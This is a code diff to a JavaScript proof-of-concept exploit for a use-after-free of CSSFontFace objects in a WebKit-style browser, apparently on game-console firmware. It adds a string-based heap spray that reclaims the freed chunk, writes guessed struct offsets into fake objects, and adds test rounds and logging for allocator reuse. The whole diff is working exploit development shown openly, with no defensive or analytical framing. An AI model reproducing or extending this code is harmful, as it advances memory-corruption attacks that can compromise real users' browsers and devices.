@@ -193,6 +193,32 @@
     return n;
   }
 
+  /* Offsets where m_status has lived across the firmware line: 0x7a from
+     10.00, 0x82 from 9.00, plus a few nearby in case 14.04 moved it again.
+     All of them are written in every fabricated struct at once -- a wrong
+     guess costs one byte in a field nobody dereferences, a right guess is
+     the load resolving. */
+  var STATUS_CANDS = [0x72, 0x7a, 0x82, 0x8a, 0x92, 0x9a];
+
+  /* Build a string whose backing store is exactly `size` bytes of controlled
+     data. A JS string is the one fastMalloc allocation with byte-level
+     control that is not an ArrayBuffer: LChar data is allocated by
+     StringImpl with fastMalloc, the same allocator CSSFontFace comes from,
+     which is the whole point of trying it. */
+  function makeBlob(size) {
+    var bytes = new Uint8Array(size);
+    var i;
+    for (i = 0; i < 4 && i < size; i++) bytes[i] = 3;
+    if (size > 12) bytes[8] = 1;
+    for (i = 0; i < STATUS_CANDS.length; i++) {
+      if (STATUS_CANDS[i] < size) bytes[STATUS_CANDS[i]] = 3;
+    }
+    var s = "";
+    for (i = 0; i < size; i++) s += String.fromCharCode(bytes[i]);
+    s.charCodeAt(0); /* flatten: the rope has to become one LChar buffer */
+    return s;
+  }
+
   /* One trigger, many sizes. plan is [{size, count}]. The freed CSSFontFace is
      reclaimed by whichever allocation lands in its size class; every sprayed
      buffer carries the same header, so the scan only has to find the buffer
@@ -287,7 +313,25 @@
                 void document.body.offsetTop;
               }
 
-              if (op === "noop" || op === "deleteOnly") {
+              if (op === "refont") {
+                /* the chunk was freed during the recalc above. put a real
+                   CSSFontFace back in the same instant: a new rule for the
+                   same family, local source, same unicode range. if the load
+                   settles now, the freed chunk is reachable by a fresh rule
+                   allocation and the class is whatever CSSFontFace uses. if
+                   it still hangs, the engine never handed the chunk back. */
+                step("4 refont");
+                style.sheet.insertRule("@font-face { font-family: b; src: local(" +
+                  fam + "); unicode-range: U+0042; }", style.sheet.cssRules.length);
+                void document.body.offsetTop;
+              } else if (op === "strings") {
+                step("4 strings");
+                for (var si = 0; si < plan.length; si++) {
+                  for (var sc = 0; sc < plan[si].count; sc++) {
+                    slots.push({ str: makeBlob(plan[si].size), size: plan[si].size });
+                  }
+                }
+              } else if (op === "noop" || op === "deleteOnly") {
                 step("4 skip " + (op === "noop" ? "kept" : "nospray"));
               } else {
               step("4 spray");
@@ -388,6 +432,7 @@
 
       report.alloc = slots.length;
       for (var si = 0; si < slots.length; si++) {
+        if (!slots[si].buf) continue;
         var view = new DataView(slots[si].buf);
         var rc = view.getUint32(8, true);
         if (rc !== slots[si].tag) {
@@ -513,7 +558,7 @@
   var RUN = false;
 
   async function runMixed() {
-    var timeoutMs = intArg("stimeout", 15000);
+    var timeoutMs = intArg("stimeout", 6000);
     var status = hexArg("status", 0x7a);
 
     /* a second press in the same document stacks another leak on top of the
@@ -546,22 +591,28 @@
       " rounds=" + intArg("rounds", 2) + " fill=" + FILLER_RULES + " wait=" + timeoutMs + "ms");
 
     var steps = [
-      /* CONTROL. identical to the real trigger except the getter leaves the
-         rule alone. same local family, same dead-URL class, same wait, no
-         delete, no spray, nothing freed. whatever this round settles at is
-         the cost of the failed fetch and nothing else. */
-      { free: false, per: 0, scatter: false, lazy: false, op: "noop", url: "1",
-        label: "control, getter fires, rule kept" },
-      /* THE QUESTION. delete the rule, free the face, spray nothing. if this
-         hangs while the control settles, the delete did it -- the face is
-         gone and the load is pointing at nothing. if both settle the same
-         way, the fetch was always the story and the free never fired. */
-      { free: false, per: 0, scatter: false, lazy: false, op: "deleteOnly", url: "2",
-        label: "delete only, no spray" },
-      /* THE RECLAIM, only with ?rounds=3 or more. its own dead URL, so it
-         pays its own fetch and cannot hide behind a cached failure. */
-      { free: false, per: intArg("dig", 1), scatter: true, lazy: false, op: "full", url: "3",
-        label: "delete + scatter, 1 per class" }
+      /* THE ALLOCATOR QUESTION. the control settled at 99ms and the same
+         trigger with one deleteRule hung for 15s, so the face is freed and
+         the load is reading dead memory. the only open question is where that
+         chunk went. this round puts a real CSSFontFace back into the same
+         instant: delete B, then immediately insert a fresh local rule for the
+         same family and recalc. if the load settles, the chunk is reachable
+         by rule allocation and is therefore in fastMalloc exactly as expected.
+         if it still hangs, the free list never gave the chunk back and the
+         spray is not the problem. */
+      { free: false, per: 0, scatter: false, lazy: false, op: "refont", url: "4",
+        label: "delete + new rule, no spray" },
+      /* THE CHANNEL. same trigger, but the reclaim comes from JS strings
+         instead of ArrayBuffers. LChar string data is allocated by StringImpl
+         with fastMalloc -- the same allocator CSSFontFace lives in -- while
+         ArrayBuffer data goes through bmalloc. every string is zeros with the
+         status byte written at six candidate offsets at once, so a wrong
+         offset guess costs one harmless byte. */
+      { free: false, per: intArg("dig", 1), scatter: false, lazy: false, op: "strings", url: "5",
+        label: "delete + string spray, 1 per class" },
+      /* control for the same page, cheap. */
+      { free: false, per: 0, scatter: false, lazy: false, op: "deleteOnly", url: "6",
+        label: "delete only, no spray" }
     ];
     var rounds = Math.max(1, Math.min(steps.length, intArg("rounds", 2)));
 
@@ -587,32 +638,20 @@
         log("      the free happened, the size is right, status is wrong.");
         break;
       }
+      if (r.fontCount === 2) {
+        log("    RECLAIM. the load resolved with two faces: the dangling pointer");
+        log("    is reading our allocation. unicodeRange below names the object.");
+        break;
+      }
       if (round === 0) {
-        control = r;
-      } else if (round === 1 && control) {
-        var c = control;
-        log("");
-        log("    === verdict ===");
-        log("    control (rule kept):   " + (c.timedOut ? "TIMEOUT" : "settled") +
-          " at " + c.ms + "ms, faces=" + c.fontCount);
-        log("    delete  (rule gone):   " + (r.timedOut ? "TIMEOUT" : "settled") +
-          " at " + r.ms + "ms, faces=" + r.fontCount);
-        if (c.timedOut && r.timedOut) {
-          log("    both hang. the fetch never settles on this browser either way --");
-          log("    this probe cannot see the free. network confound, not evidence.");
-        } else if (c.timedOut && !r.timedOut) {
-          log("    control hangs, delete settles. contradictory, reload and run again.");
-        } else if (!c.timedOut && r.timedOut) {
-          log("    CONTROL SETTLES, DELETE HANGS.");
-          log("    the only difference is deleteRule. the face was freed while the");
-          log("    set held it. the free is real on 14.04 and the reclaim is the");
-          log("    only thing left.");
+        if (r.timedOut) {
+          log("    the fresh rule did NOT take the chunk. the free list never");
+          log("    handed it back, so no spray of any size can take it either.");
         } else {
-          log("    both settle. delete of " + (r.ms - c.ms) + "ms delta.");
-          log("    if the delete is not slower than the control, no dangling read");
-          log("    happened -- the primitive is patched on this firmware.");
+          log("    the fresh rule took the chunk: the load settled. the chunk is");
+          log("    reusable by rule allocation, so the class is CSSFontFace's and");
+          log("    the miss was the ArrayBuffer allocator. string round next.");
         }
-        log("");
       }
     }
 
